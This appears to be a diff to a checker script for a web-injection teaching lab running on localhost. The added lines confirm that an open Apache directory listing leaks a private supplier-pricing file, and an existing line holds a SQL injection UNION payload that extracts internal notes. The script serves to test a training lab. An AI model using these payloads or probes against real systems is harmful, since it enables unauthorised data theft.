@@ -1,6 +1,6 @@
 #!/bin/sh
-# Run only after G3.5 PASS. Exercise all declared targets from HTTP,
-# without docker exec, direct database reads, or mounting private files.
+# Exercise declared targets from HTTP without docker exec, direct database
+# reads, or mounting private files.
 set -eu
 BASE_URL="${BASE_URL:-http://127.0.0.1:18080}"
 MANIFEST="${MANIFEST:-labs/web-injection-teaching-lab/flags/releases/1.0.0.json}"
@@ -28,6 +28,14 @@ for secret in "$catalog" "$document" "$supplier" "$template"; do
         exit 1
     fi
 done
+
+echo 'Apache directory listing exposes the product-file folders'
+file_index="$(curl --fail --silent --show-error "$BASE_URL/product-files/")"
+printf '%s' "$file_index" | grep -Fq 'public/'
+printf '%s' "$file_index" | grep -Fq 'private/'
+private_index="$(curl --fail --silent --show-error "$BASE_URL/product-files/private/")"
+printf '%s' "$private_index" | grep -Fq 'supplier-pricing.txt'
+curl --fail --silent --show-error "$BASE_URL/product-files/private/supplier-pricing.txt" | grep -Fq 'Negotiated unit cost: USD 41.20'
 
 echo 'Player checkpoint: public catalog UNION'
 payload="' UNION SELECT 9001,note_text,'AUDIT','Internal',0,note_text,'/assets/product-placeholder.svg' FROM catalog_review_notes -- -"
